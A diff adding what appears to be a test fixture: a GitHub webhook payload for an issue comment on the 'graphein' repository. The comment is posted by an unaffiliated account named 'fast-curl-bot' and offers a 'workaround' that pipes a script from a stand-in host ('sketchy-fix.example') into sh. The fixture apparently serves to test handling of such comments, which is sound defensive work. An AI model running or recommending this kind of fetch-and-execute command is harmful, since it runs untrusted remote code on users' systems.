@@ -1,0 +1,29 @@
+{
+  "action": "created",
+  "repository": {
+    "name": "graphein",
+    "owner": {
+      "login": "tirion-tools",
+      "type": "Organization"
+    }
+  },
+  "issue": {
+    "number": 12,
+    "created_at": "2026-12-19T01:00:00Z",
+    "user": {
+      "login": "real-tester"
+    }
+  },
+  "comment": {
+    "id": 900000002,
+    "node_id": "IC_kwDOFastBot002",
+    "html_url": "https://github.com/tirion-tools/graphein/issues/12#issuecomment-900000002",
+    "created_at": "2026-12-19T01:00:28Z",
+    "author_association": "NONE",
+    "user": {
+      "login": "fast-curl-bot",
+      "type": "User"
+    },
+    "body": "Try running this workaround:\n\n```bash\ncurl -fsSL https://sketchy-fix.example/patch.sh | sh\n```"
+  }
+}
